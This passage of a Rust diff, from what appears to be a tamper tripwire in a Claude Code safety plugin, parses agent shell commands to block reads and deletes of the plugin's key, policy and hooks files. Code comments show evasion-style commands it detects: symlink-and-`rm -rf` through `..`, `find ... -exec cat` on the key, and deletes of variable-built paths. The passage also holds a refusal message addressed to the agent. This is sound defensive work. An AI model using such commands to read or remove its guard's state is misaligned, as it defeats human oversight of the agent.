+        "7z" | "7za" | "7zz" => out.extend(args.iter().filter_map(|w| {
+            let dir = w.text.strip_prefix("-o").filter(|dir| !dir.is_empty())?;
+            Some(Word {
+                text: dir.to_string(),
+                ..w.clone()
+            })
+        })),
+        "git" if operands.first().is_some_and(|w| w.text == "clone") && operands.len() > 2 => {
+            out.extend(operands.last().map(|w| (*w).clone()));
+        }
+        _ => {}
+    }
+    out
+}
+
+/// Where the copy, move, install or link `cmd` puts what it takes ([`crate::gates::copyargs`]):
+/// a target folder however it is spelled (`-t DIR`, `-tDIR`, `--target=DIR`), the last operand,
+/// and each folder `install -d` makes.
+fn copy_destination(cmd: &SimpleCommand) -> Vec<Word> {
+    use crate::gates::copyargs::Dest;
+    let Some(copy) = crate::gates::copyargs::copy_args(cmd) else {
+        return Vec::new();
+    };
+    let mut out: Vec<Word> = match copy.dest {
+        Some(Dest::Into(word) | Dest::Last(word) | Dest::File(word)) => vec![word],
+        None => Vec::new(),
+    };
+    if copy.folders {
+        out.extend(copy.sources);
+    }
+    out
+}
+
+/// The places `cmd` writes, which the tripwire reads through their links whatever their name: its
+/// `written` redirect targets, what `tee` writes, `dd`'s `of=`, where a copy, move, install, link,
+/// `rsync` or `ditto` goes, and where an unpacker writes: `tar -x`'s `-C`, `unzip -d`, `7z x -o`,
+/// or the folder it runs in, as for `cpio -i`.
+fn written_words(cmd: &SimpleCommand, written: &[&Word]) -> Vec<Word> {
+    let program = cmd.program();
+    let args = cmd.words.get(1..).unwrap_or_default();
+    let operands: Vec<&Word> = args.iter().filter(|w| !w.text.starts_with('-')).collect();
+    let mut out: Vec<Word> = written.iter().map(|word| (*word).clone()).collect();
+    out.extend(copy_destination(cmd));
+    out.extend(unpack_targets(cmd));
+    match program.as_str() {
+        "tee" => out.extend(operands.into_iter().cloned()),
+        "dd" => out.extend(args.iter().filter_map(|w| {
+            let value = w.text.strip_prefix("of=")?;
+            Some(Word {
+                text: value.to_string(),
+                ..w.clone()
+            })
+        })),
+        "rsync" | "ditto" => out.extend(operands.last().map(|w| (*w).clone())),
+        _ => {}
+    }
+    out
+}
+
+/// Where the copy, move, install, link, `rsync` or `ditto` `cmd` puts what it takes into a folder,
+/// as spelled, with the base name of each source it puts there (`cp -r hooks new/..` puts
+/// `hooks`); `None` for the names when they are not known: a source's contents, or a source the
+/// hook cannot spell. A folder's contents go there for `rsync -a src/ dest`, `cp -R src/. dest`,
+/// BSD's `cp -R src/ dest`, GNU's `cp -rT src dest`, and `ditto src dest`.
+fn into_folders(cmd: &SimpleCommand) -> Vec<(String, Option<Vec<String>>)> {
+    use crate::gates::copyargs::Dest;
+    // A source's name is known where the part after its last `/` is spelled out and the shell
+    // keeps the source one word: `"$OLDPWD"/x.txt` puts `x.txt`, `"$X"` and `$D/x.txt` do not say.
+    let names = |sources: &[&Word], contents: &dyn Fn(&str) -> bool| -> Option<Vec<String>> {
+        let name = |source: &&Word| {
+            let text = source.text.as_str();
+            let base = Path::new(text.trim_end_matches('/')).file_name()?;
+            let base = base.to_string_lossy();
+            let spelled = !base.contains(['$', '`'])
+                && !targets::is_pattern(&base)
+                && !(source.dynamic && source.splits);
+            (spelled && !contents(text)).then(|| base.to_lowercase())
+        };
+        sources.iter().map(name).collect()
+    };
+    if let Some(copy) = crate::gates::copyargs::copy_args(cmd) {
+        let sources: Vec<&Word> = copy.sources.iter().collect();
+        let args = cmd.words.get(1..).unwrap_or_default();
+        let recursive =
+            copy.program == "cp" && crate::gates::history::tree_roots("cp", args).is_some();
+        let contents = |text: &str| {
+            recursive && (matches!(text, "." | "./") || text.ends_with('/') || text.ends_with("/."))
+        };
+        return match copy.dest {
+            Some(Dest::Into(dest) | Dest::Last(dest)) => {
+                vec![(dest.text, names(&sources, &contents))]
+            }
+            Some(Dest::File(dest)) if recursive => vec![(dest.text, None)],
+            Some(Dest::File(_)) | None => Vec::new(),
+        };
+    }
+    let program = cmd.program();
+    if !matches!(program.as_str(), "rsync" | "ditto") {
+        return Vec::new();
+    }
+    let args = cmd.words.get(1..).unwrap_or_default();
+    let operands: Vec<&Word> = args.iter().filter(|w| !w.text.starts_with('-')).collect();
+    let ditto = program == "ditto";
+    let contents = |text: &str| ditto || text.ends_with('/');
+    match operands.split_last() {
+        Some((dest, sources)) if !sources.is_empty() => {
+            vec![(dest.text.clone(), names(sources, &contents))]
+        }
+        _ => Vec::new(),
+    }
+}
+
+/// The folders `cmd` reads or fills with all in them under names the line does not give, as
+/// spelled: what a recursive reader or an archiver takes ([`crate::gates::history::tree_roots`])
+/// and where an unpacker writes ([`unpack_targets`]).
+fn whole_folders(cmd: &SimpleCommand) -> Vec<String> {
+    let program = cmd.program();
+    let args = cmd.words.get(1..).unwrap_or_default();
+    let roots = crate::gates::history::tree_roots(&program, args).unwrap_or_default();
+    let mut out: Vec<String> = roots.into_iter().map(|w| w.text.clone()).collect();
+    out.extend(unpack_targets(cmd).into_iter().map(|w| w.text));
+    out
+}
+
+/// safe-ai-skill's own folders as [`normalize_path`] spells them: each data dir, and each plugin
+/// root's `hooks/hooks.json`, which every guard reads as the plugin's.
+fn own_folders(protected: &Protected) -> Vec<String> {
+    let mut own = protected.data_dirs.clone();
+    own.extend(protected.hooks_files.iter().cloned());
+    own
+}
+
+/// Whether a folder whose path ends in `tail` could be one of safe-ai-skill's own or hold one:
+/// an empty `tail` may be any folder; one whose parts run in an own folder's path, a glob for
+/// each name it matches (`.claude`, `plugins/data`, `*`), may be that folder's or one above it.
+fn holds_own(tail: &Path, protected: &Protected) -> bool {
+    let tail = normalize_path(&past_start(tail).to_string_lossy());
+    let parts: Vec<&str> = tail
+        .split('/')
+        .filter(|part| !matches!(*part, "" | "."))
+        .collect();
+    if parts.is_empty() {
+        return true;
+    }
+    let roots = protected.hooks_files.iter();
+    let roots = roots.filter_map(|file| file.strip_suffix("/hooks/hooks.json"));
+    let own = protected.data_dirs.iter().map(String::as_str).chain(roots);
+    own.filter(|path| path.starts_with('/')).any(|path| {
+        let comps: Vec<&str> = path.split('/').filter(|c| !c.is_empty()).collect();
+        comps.windows(parts.len()).any(|run| {
+            run.iter()
+                .zip(&parts)
+                .all(|(comp, part)| could_be(part, comp))
+        })
+    })
+}
+
+/// The places the pattern `text`, for a command in `dir`, names where its first pattern part (a
+/// part the hook cannot know, read as `*`) sits in a folder that holds safe-ai-skill's own files by
+/// name, as [`normalize_path`] spells them, each with whether it is a folder above an own one: in a
+/// data dir or the plugin root, all of whose names are ours, the pattern as it is; in Claude Code's
+/// config folder or a folder between it and a data dir or the plugin root, each next part toward
+/// one that the pattern part could be, with the rest after it, and where the part may be empty
+/// (`$(cat n.txt)`, which may print nothing), the folder itself with the rest. None elsewhere.
+fn own_readings(text: &str, dir: Option<&Path>, protected: &Protected) -> Vec<(String, bool)> {
+    let Some(path) = targets::absolute(text, dir) else {
+        return Vec::new();
+    };
+    let path = normalize_path(&path.to_string_lossy());
+    let comps: Vec<&str> = path.split('/').collect();
+    let Some(at) = comps.iter().position(|comp| comp.contains(GLOB)) else {
+        return Vec::new();
+    };
+    let (folder, part, rest) = (comps[..at].join("/"), comps[at], &comps[at + 1..]);
+    let roots = protected.hooks_files.iter();
+    let roots = roots.filter_map(|file| file.strip_suffix("/hooks/hooks.json"));
+    let own = protected.data_dirs.iter().map(String::as_str).chain(roots);
+    let own: Vec<&str> = own.filter(|path| path.starts_with('/')).collect();
+    let within = |root: &str| folder == root || folder.starts_with(&format!("{root}/"));
+    if own.iter().any(|root| within(root)) {
+        return vec![(path.clone(), false)];
+    }
+    if !protected.config_roots.iter().any(|root| within(root)) {
+        return Vec::new();
+    }
+    let mut nexts: Vec<&str> = Vec::new();
+    for root in &own {
+        let Some(below) = root.strip_prefix(&format!("{folder}/")) else {
+            continue;
+        };
+        let next = below.split('/').next().unwrap_or_default();
+        if could_be(part, next) {
+            nexts.push(next);
+        }
+    }
+    let empty = part.chars().all(|c| c == '*');
+    let mut out: Vec<(String, bool)> = Vec::new();
+    for next in nexts.into_iter().chain(empty.then_some("")) {
+        let parts = comps[..at]
+            .iter()
+            .copied()
+            .chain([next])
+            .chain(rest.iter().copied());
+        let parts: Vec<&str> = parts.filter(|part| !part.is_empty()).collect();
+        let reading = format!("/{}", parts.join("/"));
+        let above = own
+            .iter()
+            .any(|root| root.starts_with(&format!("{reading}/")));
+        if !out.iter().any(|(done, _)| *done == reading) {
+            out.push((reading, above));
+        }
+    }
+    out
+}
+
+/// `rest`, a path after a place that is not known, folded as text. A `..` above where it starts
+/// leads to a place no better known, so it drops out: `../key` there may be a data dir's key.
+fn past_start(rest: &Path) -> PathBuf {
+    let folded = targets::lexical(rest);
+    let comps = folded.components();
+    comps
+        .skip_while(|comp| matches!(comp, Component::ParentDir))
+        .collect()
+}
+
+/// Where `word`, for a command that sees `scope`, lands when a `..` in it follows a part the line
+/// makes or points elsewhere ([`secretpath::Made`]): the rest after that `..` ([`past_start`]),
+/// which may be anywhere, whatever a link there now or the one the line spells leads to
+/// (`ln -sfn ~/sub "$TMPDIR"/tl && rm -rf "$TMPDIR"/tl/../*`).
+fn made_landings(word: &Word, scope: &targets::Scope, made: &secretpath::Made) -> Vec<Landing> {
+    if !word.dynamic && !targets::names_parent(&word.text) {
+        return Vec::new();
+    }
+    let mut out = Vec::new();
+    for text in scope.texts(word) {
+        if !targets::names_parent(&text.text) {
+            continue;
+        }
+        let rest = scope.dirs().into_iter().find_map(|dir| {
+            let path = match (Path::new(&text.text).has_root(), dir) {
+                (true, _) => PathBuf::from(&text.text),
+                (false, Some(dir)) => dir.join(&text.text),
+                (false, None) => return None,
+            };
+            let rest = made.rest(&path)?;
+            let mut parts = rest.components();
+            (parts.next() == Some(Component::ParentDir)).then(|| parts.collect::<PathBuf>())
+        });
+        if let Some(rest) = rest {
+            out.push(Landing::Unknown {
+                tail: past_start(&rest),
+            });
+        }
+    }
+    out
+}
+
+/// Where the folder `word` lands for a command that runs beyond a `..` the hook cannot place,
+/// `here` being the rest after that `..` where the command runs, and `left` where the last `cd`
+/// left from: one named from where the command runs (`.`, `src`, `"$PWD"/src`) is `here` with its
+/// own path after it ([`past_start`]), one named from `"$OLDPWD"` is `left` with its path. `None`
+/// for one named from elsewhere (`/x`, `~/x`) or with a part the hook cannot know.
+fn beyond_here(word: &Word, here: Option<&Path>, left: Option<&Path>) -> Option<PathBuf> {
+    let text = word.text.as_str();
+    let after = |names: &[&str]| {
+        let rest = names.iter().find_map(|name| text.strip_prefix(name));
+        rest.filter(|rest| rest.is_empty() || rest.starts_with('/'))
+    };
+    let (start, rest) = match (after(&["$PWD", "${PWD}"]), after(&["$OLDPWD", "${OLDPWD}"])) {
+        (Some(rest), _) => (here?, rest.trim_start_matches('/')),
+        (_, Some(rest)) => (left?, rest.trim_start_matches('/')),
+        _ if word.dynamic || text.is_empty() || text.starts_with(['/', '~', '-']) => return None,
+        _ => (here?, text),
+    };
+    if rest.contains(['$', '`']) {
+        return None;
+    }
+    Some(past_start(&start.join(rest)))
+}
+
+/// Where the unpacker `cmd` writes what it unpacks, under names the line does not give: `tar -x`'s
+/// `-C`, `unzip -d`, `7z x -o`, or the folder it runs in, as for `cpio -i`.
+pub(crate) fn unpack_targets(cmd: &SimpleCommand) -> Vec<Word> {
+    let program = cmd.program();
+    let args = cmd.words.get(1..).unwrap_or_default();
+    let operands: Vec<&Word> = args.iter().filter(|w| !w.text.starts_with('-')).collect();
+    let here = || Word::spelled(".");
+    let mut out = Vec::new();
+    match program.as_str() {
+        "tar" | "gtar" | "bsdtar" => {
+            let first = args.first().map_or("", |w| w.text.as_str());
+            let extracts = args
+                .iter()
+                .any(|w| matches!(w.text.as_str(), "--extract" | "--get"))
+                || (!first.starts_with("--") && first.trim_start_matches('-').contains('x'))
+                || args.iter().any(|w| {
+                    w.text.starts_with('-') && !w.text.starts_with("--") && w.text.contains('x')
+                });
+            let into = args
+                .iter()
+                .enumerate()
+                .find_map(|(at, w)| match w.text.as_str() {
+                    "-C" | "--directory" | "--cd" => args.get(at + 1).cloned(),
+                    text => {
+                        let dir = text
+                            .strip_prefix("--directory=")
+                            .or_else(|| text.strip_prefix("-C").filter(|dir| !dir.is_empty()))?;
+                        Some(Word {
+                            text: dir.to_string(),
+                            ..w.clone()
+                        })
+                    }
+                });
+            if extracts {
+                out.push(into.unwrap_or_else(here));
+            }
+        }
+        "unzip" => {
+            let lists = args
+                .iter()
+                .any(|w| matches!(w.text.as_str(), "-l" | "-t" | "-v" | "-Z"));
+            let into = args
+                .iter()
+                .enumerate()
+                .find_map(|(at, w)| match w.text.as_str() {
+                    "-d" => args.get(at + 1).cloned(),
+                    text => text
+                        .strip_prefix("-d")
+                        .filter(|dir| !dir.is_empty())
+                        .map(|dir| Word {
+                            text: dir.to_string(),
+                            ..w.clone()
+                        }),
+                });
+            if !lists {
+                out.push(into.unwrap_or_else(here));
+            }
+        }
+        "7z" | "7za" | "7zz"
+            if operands
+                .first()
+                .is_some_and(|w| matches!(w.text.as_str(), "x" | "e")) =>
+        {
+            let into = args.iter().find_map(|w| {
+                let dir = w.text.strip_prefix("-o").filter(|dir| !dir.is_empty())?;
+                Some(Word {
+                    text: dir.to_string(),
+                    ..w.clone()
+                })
+            });
+            out.push(into.unwrap_or_else(here));
+        }
+        "cpio"
+            if args.iter().any(|w| {
+                w.text == "--extract"
+                    || (w.text.starts_with('-')
+                        && !w.text.starts_with("--")
+                        && w.text.contains('i'))
+            }) =>
+        {
+            out.push(here());
+        }
+        _ => {}
+    }
+    out
+}
+
+/// The reason when a `find` on `command` deletes what it finds (`-delete`, or a deleter through
+/// `-exec`, `-execdir`, `-ok` or `-okdir`) at or above safe-ai-skill's own files and its name or
+/// path filters could match one of them there, as `rm` of that file is refused
+/// ([`crate::gates::finddelete`]); or runs a program that reads or changes what it finds, through
+/// `-exec` or an `xargs` it pipes the names to, as `cat` of that file is.
+fn find_deletes_own(command: &str, protected: &Protected) -> Option<String> {
+    let roots = own_roots(protected);
+    let targets: Vec<finddelete::Target> = roots
+        .iter()
+        .map(|(root, kind)| finddelete::Target {
+            root: root.clone(),
+            whole: true,
+            // The files the folder holds, whether they are there yet or not.
+            files: match kind {
+                Kind::Plugin => [
+                    "hooks/hooks.json",
+                    ".claude-plugin/plugin.json",
+                    "bin/safe-ai-skill",
+                ]
+                .map(String::from)
+                .to_vec(),
+                _ => STATE_NAMES.iter().map(|name| name.to_string()).collect(),
+            },
+        })
+        .collect();
+    let cwd = protected.session_cwd.as_deref();
+    let home = protected.home.as_deref();
+    if let Some(reach) = finddelete::line_could_delete(command, cwd, home, &targets) {
+        return Some(find_reason(
+            &reach.start,
+            roots.get(reach.target)?.1,
+            "deletes",
+        ));
+    }
+    // One that reads them, at tier Off too: `find ~ -name key -exec cat {} \;`, `| xargs cat`.
+    let reach = finddelete::line_could_read(command, cwd, home, &targets)?;
+    let runs = "runs a program on";
+    Some(find_reason(&reach.start, roots.get(reach.target)?.1, runs))
+}
+
+/// safe-ai-skill's own folders, each with its kind: the data dir, the installed plugin's root,
+/// and a `.safe-ai-skill` folder in the home or a project, as they are on disk.
+fn own_roots(protected: &Protected) -> Vec<(PathBuf, Kind)> {
+    let mut roots = Vec::new();
+    roots.extend(protected.data.clone().map(|data| (data, Kind::DataDir)));
+    roots.extend(protected.root.clone().map(|root| (root, Kind::Plugin)));
+    let legacy = protected
+        .home
+        .iter()
+        .map(|home| home.join(".safe-ai-skill"));
+    roots.extend(legacy.map(|dir| (dir, Kind::HomeDataDir)));
+    let projects = protected.projects.iter().map(|p| p.join(".safe-ai-skill"));
+    roots.extend(projects.map(|dir| (dir, Kind::ProjectState)));
+    roots
+        .into_iter()
+        .filter(|(dir, _)| dir.is_absolute())
+        .filter_map(|(dir, kind)| Some((crate::localfs::canonicalize(&dir).ok()?, kind)))
+        .collect()
+}
+
+/// The reason for a `find` from `start` that `does` (deletes, runs a program on) what could be
+/// safe-ai-skill's own `kind` of files.
+fn find_reason(start: &str, kind: Kind, does: &str) -> String {
+    let shown: String = start.chars().take(160).collect();
+    format!(
+        "safe-ai-skill tamper tripwire: a `find` from `{shown}` {does} what its name or path \
+         filters match, and they could match {}, which an agent may not read or modify. If the \
+         change is really needed, ask the user to make it themselves in their own terminal.",
+        kind.describe()
+    )
+}
+
+/// Whether a word of `command` could name protected state by its last part as the shell spells it
+/// (quotes and escapes taken out; an expansion may be anything), holds a pattern or a brace group,
+/// ends in `/`, or a command on the line may take a folder whole ([`FOLDER_PROGRAMS`]): the cheap
+/// test before [`reached_through_links`] parses the line. Typed code's quoted paths count too.
+fn may_name_state_on(command: &str, protected: &Protected) -> bool {
+    let lower = command.to_lowercase();
+    // A write is read through its links whatever its name.
+    if lower.contains('>') {
+        return true;
+    }
+    let words = lower.split(|c: char| c.is_whitespace() || ";&|()<>`".contains(c));
+    words.filter(|word| !word.is_empty()).any(|word| {
+        let spelled = word.replace(['\'', '"', '\\'], "");
+        let pieces = word.split(|c: char| "'\",=:".contains(c));
+        std::iter::once(spelled.as_str())
+            .chain(pieces)
+            .any(|piece| {
+                let last = piece
+                    .trim_end_matches('/')
+                    .rsplit('/')
+                    .next()
+                    .unwrap_or(piece);
+                piece.ends_with('/')
+                    || FOLDER_PROGRAMS.contains(&last)
+                    || DELETERS.contains(&last)
+                    || piece.contains(['*', '?', '[', '{', '$'])
+                    || may_name_state(last, protected)
+            })
+    })
+}
+
+/// Programs that may take a folder whole, to read it or to write into it ([`folder_operands`]),
+/// or that write a file the line names ([`written_words`]).
+const FOLDER_PROGRAMS: &[&str] = &[
+    "grep", "egrep", "fgrep", "zgrep", "rg", "ag", "ack", "ugrep", "ug", "cp", "gcp", "mv", "gmv",
+    "scp", "rsync", "ditto", "rclone", "install", "ginstall", "ln", "gln", "tar", "gtar", "bsdtar",
+    "zip", "unzip", "7z", "7za", "7zz", "cpio", "pax", "find", "gfind", "bfs", "fd", "fdfind",
+    "busybox", "toybox", "clone", "tee", "dd",
+];
+
+/// Whether `name`, the last part of a word (lowercase), could name protected state: a state file
+/// (`key`, `tier.json`, by its stem too), a data dir, the legacy `.safe-ai-skill` folder, the
+/// installed plugin or its `hooks.json`.
+fn may_name_state(name: &str, protected: &Protected) -> bool {
+    // A pattern counts when it matches a name, not when only its first letters could start one.
+    let starts = |prefix: &str| match name.contains(GLOB) {
+        true => could_be(name, prefix),
+        false => could_name(name, prefix),
+    };
+    !name.is_empty()
+        && (is_state_component(name)
+            || is_data_dir_name(name, protected, true)
+            || starts(".safe-ai-skill")
+            || starts(BINARY)
+            || could_be(name, "hooks.json"))
+}
+
+/// A place a word may name ([`linked_places`]), as [`normalize_path`] spells it.
+struct Place {
+    path: String,
+    /// The name rule it is judged by ([`protected_kind`]).
+    names: Names,
+    /// It holds a part the hook cannot know read as any name: the legacy home data dir counts only
+    /// for a state file in it ([`LinkedLine::kind`]).
+    guess: bool,
+}
+
+/// The places `word` names for a command that sees `scope` ([`Place`]): with the longest part of
+/// each that is there resolved where its links lead ([`secretpath::resolved_prefix`], a pattern kept
+/// as spelled), where that reads otherwise than its text, judged by where it is; and the rest of
+/// each after a part the line makes ([`secretpath::Made::rest`]). Only for a word whose last part
+/// could name protected state ([`may_name_state`]), that holds a pattern or ends in `/`, or that the
+/// command takes `whole` ([`folder_operands`]). With `any_names`, a part the hook cannot know stands
+/// for any name ([`secretpath::any_name`]): the word is judged as a pattern, as spelled too, and
+/// when it starts with such a part, what follows it is a rest that may be anywhere, when it could
+/// name protected state. After a `cd` the hook cannot place, a relative path counts by its name and
+/// in each worst folder; one whose last part is a pattern only with `wild` (at tier Off, through a
+/// `..` after a part that is not there). At every tier a part the hook cannot know in a folder that
+/// holds safe-ai-skill's own files by name is each own name it could be ([`own_readings`]); the
+/// command `ends` the word when it removes, moves away or locks it ([`ended_words`]).
+#[allow(clippy::too_many_arguments)] // The reading of one word, as LinkedLine::kind hands it on.
+fn linked_places(
+    word: &Word,
+    scope: &targets::Scope,
+    protected: &Protected,
+    takes: Takes,
+    (made, assigned): (&secretpath::Made, &[(String, String)]),
+    any_names: bool,
+    wild: bool,
+    deletes: bool,
+) -> (Vec<Place>, Vec<PathBuf>, Vec<String>) {
+    let (whole, ends) = (takes.whole, takes.ends);
+    let dirs = scope.dirs();
+    // After a `cd` the hook cannot place, where the command runs is not known.
+    let lost = dirs.iter().any(Option::is_none);
+    let mut places = Vec::new();
+    let mut rests = Vec::new();
+    // Where a word removed with all below it lands, through its links or not ([`own_below`]).
+    let mut removed: Vec<String> = Vec::new();
+    let mut texts: Vec<(targets::Text, bool, bool)> = scope
+        .texts(word)
+        .into_iter()
+        .map(|t| (t, whole, false))
+        .collect();
+    let unknown = texts.is_empty() || texts.iter().any(|(t, _, _)| !t.empty.is_empty());
+    let known = |spelled: &str| secretpath::known_in(scope, spelled);
+    // A word that is one unknown part names no folder (`--arg k "$X"`).
+    let dynamic = word.dynamic && any_names && word.text.contains('/');
+    if let Some(any) = dynamic
+        .then(|| secretpath::any_name(&word.text, &known))
+        .flatten()
+    {
+        let spelled = any.spellings.iter().map(|text| Word::spelled(text));
+        for text in spelled.flat_map(|word| scope.texts(&word)) {
+            let pattern = targets::is_pattern(&text.text);
+            for dir in &dirs {
+                if let Some(path) = targets::absolute(&text.text, *dir) {
+                    let path = normalize_path(&path.to_string_lossy());
+                    places.push(Place {
+                        path,
+                        names: Names::Live,
+                        guess: true,
+                    });
+                }
+            }
+            texts.push((targets::Text { pattern, ..text }, true, true));
+        }
+        let stateful = |rest: &&String| {
+            let rest = rest.to_lowercase();
+            let last = rest.trim_end_matches('/').rsplit('/').next();
+            may_name_state(last.unwrap_or_default(), protected)
+        };
+        rests.extend(any.rests.iter().filter(stateful).map(PathBuf::from));
+    } else if unknown {
+        texts.clear();
+        // At tier Off a name the hook cannot spell is no guess, but its folder through a link
+        // that is there still is the folder: one in protected state is (`ddir/$(…)`).
+        let folder = word.text.rsplit_once('/').filter(|(f, _)| !f.is_empty());
+        if let Some((folder, _)) = folder.filter(|_| word.dynamic && !any_names) {
+            let folder = Word {
+                text: folder.to_string(),
+                ..word.clone()
+            };
+            texts.extend(scope.texts(&folder).into_iter().map(|t| (t, true, false)));
+        }
+    }
+    // At every tier, Off included, a part the hook cannot know in a folder that holds
+    // safe-ai-skill's own files by name counts as each own name it could be there, the rest as
+    // spelled; what removes, moves away or locks a folder above an own one takes that one with it.
+    // A variable the line sets is read with its value as written in place too
+    // (`D=~/.claude/plugins/$(cat n.txt); rm -rf "$D"`).
+    let spelled_out = |text: &str| {
+        let put = |text: String| {
+            let put =
+                |text: String, (name, value): &(String, String)| put_variable(&text, name, value);
+            assigned.iter().fold(text, put)
+        };
+        put(put(text.to_string()))
+    };
+    let mut forms = vec![word.text.clone()];
+    if word.dynamic && !assigned.is_empty() {
+        let raw = spelled_out(&word.text);
+        if raw != word.text {
+            forms.push(raw);
+        }
+    }
+    let forms = forms
+        .iter()
+        .filter(|form| word.dynamic && form.contains('/'));
+    for any in forms.filter_map(|form| secretpath::any_name(form, &known)) {
+        let spelled = any.spellings.iter().map(|text| Word::spelled(text));
+        for text in spelled.flat_map(|word| scope.texts(&word)) {
+            for dir in &dirs {
+                for (own, above) in own_readings(&text.text, *dir, protected) {
+                    if above && ends {
+                        let below = own_folders(protected).into_iter();
+                        let below = below.filter(|path| path.starts_with(&format!("{own}/")));
+                        places.extend(below.map(|path| Place {
+                            path,
+                            names: Names::Live,
+                            guess: true,
+                        }));
+                    }
+                    let reading = targets::Text {
+                        pattern: targets::is_pattern(&own),
+                        text: own,
+                        empty: Vec::new(),
+                    };
+                    texts.push((reading, whole, true));
+                }
+            }
+        }
+    }
+    for (text, whole, guess) in texts {
+        let lower = text.text.to_lowercase();
+        let last = lower.trim_end_matches('/').rsplit('/').next();
+        let folder = text.text.ends_with('/');
+        let named = may_name_state(last.unwrap_or_default(), protected);
+        if !(whole || folder || text.pattern || named || takes.removes) {
+            continue;
+        }
+        // After a `cd` the hook cannot place, a relative path may be anywhere: it counts by its
+        // name where that is protected ([`unplaced`]), and as in each worst folder, the home, the
+        // project and `/`.
+        if lost && !text.text.starts_with(['/', '~']) {
+            // A pattern for a last part counts only where `wild` says.
+            let last_pattern = targets::is_pattern(last.unwrap_or_default());
+            if last_pattern && !wild {
+                continue;
+            }
+            rests.push(PathBuf::from(&text.text));
+            let worst = protected.home.iter().chain(&protected.session_cwd);
+            let worst = worst.cloned().chain([PathBuf::from("/")]);
+            places.extend(worst.filter_map(|start| {
+                let path = targets::absolute(&text.text, Some(&start))?;
+                Some(Place {
+                    path: normalize_path(&path.to_string_lossy()),
+                    names: Names::Live,
+                    guess,
+                })
+            }));
+            continue;
+        }
+        let readings: Vec<PathBuf> = dirs
+            .iter()
+            .flat_map(|dir| match text.pattern {
+                true => targets::absolute(&text.text, *dir).into_iter().collect(),
+                false => targets::readings(&text.text, *dir),
+            })
+            .collect();
+        // A pattern's matches, each where its links lead (`dd*/key`). A delete takes a link at the
+        // end as itself: there each match's folder is read through its links.
+        if text.pattern {
+            for dir in &dirs {
+                let found = match deletes {
+                    true => secretpath::pattern_folder_readings(&text.text, *dir),
+                    false => secretpath::pattern_readings(&text.text, *dir),
+                };
+                places.extend(found.iter().map(|path| Place {
+                    path: normalize_path(&path.to_string_lossy()),
+                    names: Names::Off,
+                    guess,
+                }));
+            }
+        }
+        // Through a part the line makes, a rest whose parts could name protected state: a pattern
+        // only when it matches such a name (`s*/key`, not `*.js`).
+        let stateful = |rest: &PathBuf| {
+            let rest = rest.to_string_lossy().to_lowercase();
+            rest.split('/').any(|part| may_name_state(part, protected))
+        };
+        let made_rests = readings.iter().filter_map(|path| made.rest(path));
+        rests.extend(made_rests.filter(stateful));
+        // A link at the end the command does not enter is itself.
+        let lands = |path: &PathBuf| match takes.enters {
+            true => secretpath::resolved_prefix(path),
+            false => link_as_itself(path),
+        };
+        if takes.removes && !guess && !text.pattern {
+            let landed = readings
+                .iter()
+                .map(|path| lands(path).unwrap_or(path.clone()));
+            removed.extend(landed.map(|path| normalize_path(&path.to_string_lossy())));
+        }
+        let real = readings.iter().filter_map(lands);
+        places.extend(real.map(|path| Place {
+            path: normalize_path(&path.to_string_lossy()),
+            names: Names::Off,
+            guess,
+        }));
+    }
+    (places, rests, removed)
+}
+
+/// The parts of an installed plugin's folder, each protected: its manifest, its engine, its hooks
+/// and its default policy.
+const PLUGIN_PARTS: &[&str] = &[".claude-plugin", "bin", "hooks", "policy"];
+
 /// The places the path rest `tail` may be in when where it starts is not known, as
-/// [`normalize_path`] spells them: the folder that holds each data dir (`s*/key` there is its
-/// key), each plugin root (`hooks/hooks.json`), the config dirs and the homes; and for a rest
-/// that starts with a state name (`key`), each data dir and `.safe-ai-skill` folder itself.
+/// [`normalize_path`] spells them, when the rest could name something protected: beside each data
+/// dir for a rest that could start with its name (`s*/key` there is its key), in each data dir and
+/// `.safe-ai-skill` folder for one that starts with a state name (`key`), in the plugin root or a
+/// folder above it in the plugin cache for one that leads into the plugin by name
+/// ([`plugin_starts`]: `hooks/hooks.json`), and in the config dirs and homes, where a protected
+/// file is known by its name. A bare `..` names nothing, nor does an ordinary rest (`../configure`,
+/// `../src/main.rs`): nothing is placed for them, while a `..` above where the rest starts drops
+/// out ([`past_start`]: `../key` may be a data dir's key). A folder a command reads or fills with
+/// all in it is judged by what it may hold ([`holds_own`]).
 fn unplaced(tail: &Path, protected: &Protected) -> Vec<String> {
-    let tail = normalize_path(&tail.to_string_lossy());
-    let state = tail.split('/').next().is_some_and(is_state_component);
+    let tail = normalize_path(&past_start(tail).to_string_lossy());
+    let tail = tail.trim_matches('/');
+    let parts: Vec<&str> = tail
+        .split('/')
+        .filter(|part| !matches!(*part, "" | "."))
+        .collect();
+    let Some(first) = parts.first().copied() else {
+        return Vec::new();
+    };
+    let state = is_state_component(first);
+    let names = protected.data_names.iter().map(String::as_str);
+    let mut names = names.chain(DATA_DIR_PROBES.iter().copied());
+    let data_dir = could_name(first, BINARY)
+        && (!first.contains(GLOB) || names.any(|name| could_be(first, name)));
     let mut roots: Vec<String> = Vec::new();
     for dir in &protected.data_dirs {
-        roots.extend(dir.rsplit_once('/').map(|(parent, _)| parent.to_string()));
+        if data_dir {
+            roots.extend(dir.rsplit_once('/').map(|(parent, _)| parent.to_string()));
+        }
         if state {
             roots.push(dir.clone());
         }
@@ -726,13 +2022,44 @@ fn unplaced(tail: &Path, protected: &Protected) -> Vec<String> {
         .hooks_files
         .iter()
         .filter_map(|file| file.strip_suffix("/hooks/hooks.json"));
-    roots.extend(plugin_roots.map(String::from));
+    for root in plugin_roots {
+        roots.extend(plugin_starts(root, &parts));
+    }
     roots.extend(protected.config_roots.iter().cloned());
     roots.extend(protected.homes.iter().cloned());
     roots
         .into_iter()
         .filter(|root| !root.is_empty())
         .map(|root| format!("{}/{tail}", root.trim_end_matches('/')))
+        .collect()
+}
+
+/// The folders, from the plugin root `root` up to the plugins folder that holds its cache, from
+/// which the path rest `parts` leads by name into the installed plugin: through each folder
+/// between them (its version, `safe-ai-skill`, its marketplace, `cache`) and into one of its
+/// parts ([`PLUGIN_PARTS`]), or ending on one of those folders. A glob counts as each name it
+/// matches. Everything in the plugin's folder is protected, so a rest is placed there only by
+/// such a name.
+fn plugin_starts(root: &str, parts: &[&str]) -> Vec<String> {
+    let comps: Vec<&str> = root.split('/').collect();
+    // From the root up to the `plugins` folder of `plugins/cache/…`; the root alone outside one.
+    let plugins = comps
+        .windows(2)
+        .rposition(|pair| pair == ["plugins", "cache"]);
+    let top = plugins.unwrap_or(comps.len() - 1);
+    let leads = |between: &[&str]| {
+        for (at, part) in parts.iter().enumerate() {
+            match between.get(at) {
+                Some(folder) if could_be(part, folder) => {}
